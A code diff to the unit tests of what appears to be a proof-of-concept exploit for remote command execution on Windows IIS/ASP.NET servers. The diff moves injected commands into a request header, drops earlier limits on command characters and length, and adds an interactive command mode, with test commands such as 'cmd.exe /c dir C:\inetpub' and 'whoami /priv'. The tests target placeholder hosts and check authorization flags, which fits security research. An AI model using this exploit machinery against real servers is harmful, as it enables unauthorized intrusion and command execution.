@@ -68,37 +68,37 @@ class RequestConstructionTests(unittest.TestCase):
         self.assertNotIn("+", path)
         self.assertLessEqual(len(decoded_segment), 260)
 
-    def test_command_mode_is_encoded_and_within_segment_limit(self) -> None:
+    def test_command_delivered_in_header_not_path(self) -> None:
+        material = POC.build_probe_material(
+            self.target, self.component, "command", "cmd.exe /c dir C:\\inetpub"
+        )
+        request_text = material.request.decode("ascii")
+        # Command is in the X-C header, not the URL path
+        request_line = request_text.split("\r\n", 1)[0]
+        self.assertNotIn("cmd.exe", request_line)
+        self.assertNotIn("/c", request_line)
+        self.assertIn(f"{POC.COMMAND_HEADER}: cmd.exe /c dir C:\\inetpub", request_text)
+
+    def test_command_path_within_segment_limit(self) -> None:
         path = POC.build_probe_path(
-            self.target, self.nonce, self.component, "command", "tasklist /v"
+            self.target, self.nonce, self.component, "command"
         )
         injected_segment = path.split("/(X(A))/", 1)[1].split("/...", 1)[0]
         decoded_segment = unquote(injected_segment)
         self.assertIn(f"CMD:{self.nonce}:", decoded_segment)
-        self.assertIn('Exec(\u201ctasklist /v\u201d)', decoded_segment)
-        self.assertNotIn("tasklist /v", path)
-        self.assertNotIn("+", path)
+        self.assertIn("Request.Headers", decoded_segment)
         self.assertLessEqual(len(decoded_segment), 260)
 
-    def test_long_command_is_rejected(self) -> None:
-        with self.assertRaises(POC.ProbeError):
-            POC.build_probe_path(
-                self.target,
-                self.nonce,
-                self.component,
-                "command",
-                "x" * 80,
-            )
-
-    def test_command_rejects_vb_string_delimiters(self) -> None:
-        for delimiter in POC.VB_STRING_DELIMITERS:
-            with self.subTest(delimiter=delimiter), self.assertRaises(POC.ProbeError):
-                POC.build_probe_path(
-                    self.target,
-                    self.nonce,
-                    self.component,
-                    "command",
-                    f"whoami{delimiter}",
+    def test_command_allows_slashes_and_backslashes(self) -> None:
+        # These characters were previously rejected; now they go in the header
+        for cmd in ("cmd.exe /c dir", "dir C:\\Windows", "whoami /priv"):
+            with self.subTest(cmd=cmd):
+                material = POC.build_probe_material(
+                    self.target, self.component, "command", cmd
+                )
+                self.assertIn(
+                    f"{POC.COMMAND_HEADER}: {cmd}",
+                    material.request.decode("ascii"),
                 )
 
     def test_path_has_expected_traversal_counts(self) -> None:
@@ -270,6 +270,58 @@ class CommandLineTests(unittest.TestCase):
             )
         self.assertEqual(result, 0)
         self.assertIn("Expected success body: CMD:", stdout.getvalue())
+
+    def test_interactive_requires_command_mode(self) -> None:
+        stderr = io.StringIO()
+        with contextlib.redirect_stderr(stderr), self.assertRaises(SystemExit) as error:
+            POC.main(
+                [
+                    "--confirm-authorized",
+                    "--interactive",
+                    "https://example.invalid",
+                ]
+            )
+        self.assertEqual(error.exception.code, 2)
+        self.assertIn(
+            "--interactive requires --signal-mode command", stderr.getvalue()
+        )
+
+    def test_interactive_rejects_explicit_command(self) -> None:
+        stderr = io.StringIO()
+        with contextlib.redirect_stderr(stderr), self.assertRaises(SystemExit) as error:
+            POC.main(
+                [
+                    "--confirm-authorized",
+                    "--confirm-command-execution",
+                    "--signal-mode",
+                    "command",
+                    "--interactive",
+                    "--command",
+                    "dir",
+                    "--winsxs-component",
+                    POC.SERVER_2022_COMPONENT,
+                    "https://example.invalid",
+                ]
+            )
+        self.assertEqual(error.exception.code, 2)
+        self.assertIn("omit --command", stderr.getvalue())
+
+    def test_interactive_rejects_dry_run(self) -> None:
+        stderr = io.StringIO()
+        with contextlib.redirect_stderr(stderr), self.assertRaises(SystemExit) as error:
+            POC.main(
+                [
+                    "--signal-mode",
+                    "command",
+                    "--interactive",
+                    "--dry-run",
+                    "--winsxs-component",
+                    POC.SERVER_2022_COMPONENT,
+                    "https://example.invalid",
+                ]
+            )
+        self.assertEqual(error.exception.code, 2)
+        self.assertIn("cannot be combined with --dry-run", stderr.getvalue())
 
     def test_component_attempt_cap(self) -> None:
         argv = ["--confirm-authorized", "https://example.invalid"]
